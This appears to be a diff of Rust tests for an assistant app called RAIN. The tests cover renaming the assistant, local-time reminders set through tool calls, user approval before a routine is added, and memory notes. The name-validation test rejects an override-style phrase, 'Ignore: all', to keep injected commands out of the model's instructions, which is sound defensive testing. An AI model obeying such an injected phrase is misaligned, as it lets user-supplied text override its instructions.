+    assert_eq!(
+        *host.activity.lock().expect("lock"),
+        ["Using Notes: create_note"]
+    );
+}
+
+// --- the assistant's name ------------------------------------------------------
+
+#[test]
+fn the_person_names_their_assistant_and_the_model_is_told() {
+    let (core, _dir) = core();
+    assert_eq!(core.assistant_name().expect("name"), "RAIN");
+    assert!(
+        core.current_instructions()
+            .expect("instructions")
+            .starts_with("You are RAIN, ")
+    );
+
+    let saved = core
+        .set_assistant_name("  Juniper   Bell ".into())
+        .expect("save");
+    assert_eq!(saved, "Juniper Bell");
+    assert_eq!(core.assistant_name().expect("name"), "Juniper Bell");
+    let told = core.current_instructions().expect("instructions");
+    assert!(told.starts_with("You are Juniper Bell, "), "{told}");
+    assert!(told.contains("RAIN app"));
+
+    for bad in [
+        "",
+        "   ",
+        "A name that is far too long to fit",
+        "Ignore: all",
+        "<b>x</b>",
+    ] {
+        assert!(
+            matches!(
+                core.set_assistant_name(bad.into()),
+                Err(RainError::InvalidInput { .. })
+            ),
+            "{bad:?}"
+        );
+    }
+    assert_eq!(core.assistant_name().expect("name"), "Juniper Bell");
+}
+
+#[test]
+fn the_model_sets_a_reminder_in_local_time_and_the_app_hears_of_it() {
+    let (core, _dir) = core();
+    core.set_clock("Asia/Kolkata".into(), 330);
+    let chat = core.create_conversation().expect("create");
+    let (base, server) = serve_many(vec![
+        (
+            "200 OK",
+            "text/event-stream",
+            tool_call_reply(
+                "set_reminder",
+                &format!(
+                    r#"{{"text":"Buy flowers","at":"{} 09:00"}}"#,
+                    day_after_tomorrow_in_india()
+                ),
+            ),
+        ),
+        ("200 OK", "text/event-stream", text_reply("Done, 9 AM.")),
+    ]);
+    let host = Arc::new(Host::default());
+    core.send_message(
+        chat.id,
+        "remind me to buy flowers".into(),
+        home_model(&base),
+        Arc::new(Collect::default()),
+        None,
+        Some(host.clone()),
+    )
+    .expect("send");
+    let requests = server.join().expect("server");
+    // The model knows when and where now is, and has the tools.
+    assert!(requests[0].contains("It is now"), "{}", requests[0]);
+    assert!(requests[0].contains("Asia/Kolkata, UTC+05:30"));
+    assert!(requests[0].contains(r#""name":"set_reminder""#));
+    assert!(requests[0].contains(r#""name":"remember""#));
+    // The tool answer reads the time back in local time.
+    assert!(
+        requests[1].contains(", 09:00: Buy flowers"),
+        "{}",
+        requests[1]
+    );
+    let reminders = core.reminders().expect("reminders");
+    assert_eq!(reminders.len(), 1);
+    assert_eq!(reminders[0].text, "Buy flowers");
+    // 09:00 in India is 03:30 UTC.
+    assert_eq!(reminders[0].due_at % 86_400, 3 * 3600 + 30 * 60);
+    assert_eq!(*host.reminder_syncs.lock().expect("lock"), 1);
+}
+
+#[test]
+fn reminders_must_be_ahead_and_can_be_cancelled() {
+    let (core, _dir) = core();
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .expect("time")
+        .as_secs() as i64;
+    assert!(core.add_reminder("late".into(), now - 10).is_err());
+    assert!(core.add_reminder("far".into(), now + 400 * 86_400).is_err());
+    assert!(core.add_reminder("  ".into(), now + 60).is_err());
+    let later = core.add_reminder("later".into(), now + 7200).expect("add");
+    let sooner = core.add_reminder("sooner".into(), now + 600).expect("add");
+    let ids: Vec<_> = core
+        .reminders()
+        .expect("list")
+        .into_iter()
+        .map(|r| r.id)
+        .collect();
+    assert_eq!(ids, vec![sooner.id.clone(), later.id]);
+    core.delete_reminder(sooner.id.clone()).expect("delete");
+    assert!(core.delete_reminder(sooner.id).is_err());
+    assert_eq!(core.reminders().expect("list").len(), 1);
+}
+
+#[test]
+fn a_routine_from_chat_needs_the_persons_yes() {
+    let (core, _dir) = core();
+    let chat = core.create_conversation().expect("create");
+    let call = r#"{"title":"News","prompt":"Top news?","every_minutes":1440}"#;
+    let (base, server) = serve_many(vec![
+        (
+            "200 OK",
+            "text/event-stream",
+            tool_call_reply("add_routine", call),
+        ),
+        ("200 OK", "text/event-stream", text_reply("Okay.")),
+    ]);
+    let host = Arc::new(Host::default());
+    core.send_message(
+        chat.id.clone(),
+        "news every day".into(),
+        home_model(&base),
+        Arc::new(Collect::default()),
+        None,
+        Some(host.clone()),
+    )
+    .expect("send");
+    let requests = server.join().expect("server");
+    assert!(requests[1].contains("said no"), "{}", requests[1]);
+    assert!(core.routines().expect("routines").is_empty());
+    let asked = host.asked.lock().expect("lock");
+    assert_eq!(asked.len(), 1);
+    assert_eq!(asked[0].action, "Add a routine");
+    assert!(asked[0].details.contains("Every day"));
+    drop(asked);
+
+    let (base, server) = serve_many(vec![
+        (
+            "200 OK",
+            "text/event-stream",
+            tool_call_reply("add_routine", call),
+        ),
+        ("200 OK", "text/event-stream", text_reply("Added.")),
+    ]);
+    let yes = Arc::new(Host {
+        allow: true,
+        ..Host::default()
+    });
+    core.send_message(
+        chat.id,
+        "yes do it".into(),
+        home_model(&base),
+        Arc::new(Collect::default()),
+        None,
+        Some(yes),
+    )
+    .expect("send");
+    let requests = server.join().expect("server");
+    assert!(
+        requests[1].contains("Routine \\\"News\\\" added"),
+        "{}",
+        requests[1]
+    );
+    assert_eq!(core.routines().expect("routines").len(), 1);
+}
+
+#[test]
+fn the_model_can_save_and_find_memory_notes() {
+    let (core, _dir) = core();
+    let chat = core.create_conversation().expect("create");
+    let (base, server) = serve_many(vec![
+        (
+            "200 OK",
+            "text/event-stream",
+            tool_call_reply("remember", r#"{"text":"Likes jasmine tea"}"#),
+        ),
+        (
+            "200 OK",
+            "text/event-stream",
+            tool_call_reply("search_memory", r#"{"query":"tea"}"#),
+        ),
+        ("200 OK", "text/event-stream", text_reply("Noted.")),
+    ]);
+    core.send_message(
+        chat.id,
+        "remember I like jasmine tea".into(),
+        home_model(&base),
+        Arc::new(Collect::default()),
+        None,
+        None,
+    )
+    .expect("send");
+    let requests = server.join().expect("server");
+    // Without the app there are no reminder tools, but memory still works.
+    assert!(!requests[0].contains("set_reminder"));
+    assert!(
+        requests[2].contains("- Likes jasmine tea"),
+        "{}",
+        requests[2]
+    );
+    assert_eq!(core.memory_notes().expect("notes").len(), 1);
+}
+
+/// The date two days from now in India, as YYYY-MM-DD.
+fn day_after_tomorrow_in_india() -> String {
+    let secs = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .expect("time")
+        .as_secs() as i64;
+    let z = (secs + 330 * 60).div_euclid(86_400) + 2 + 719_468;
+    let era = z.div_euclid(146_097);
+    let doe = z - era * 146_097;
+    let yoe = (doe - doe / 1460 + doe / 36_524 - doe / 146_096) / 365;
+    let doy = doe - (365 * yoe + yoe / 4 - yoe / 100);
+    let mp = (5 * doy + 2) / 153;
+    let d = doy - (153 * mp + 2) / 5 + 1;
+    let m = if mp < 10 { mp + 3 } else { mp - 9 };
+    let y = yoe + era * 400 + i64::from(m <= 2);
+    format!("{y:04}-{m:02}-{d:02}")
+}
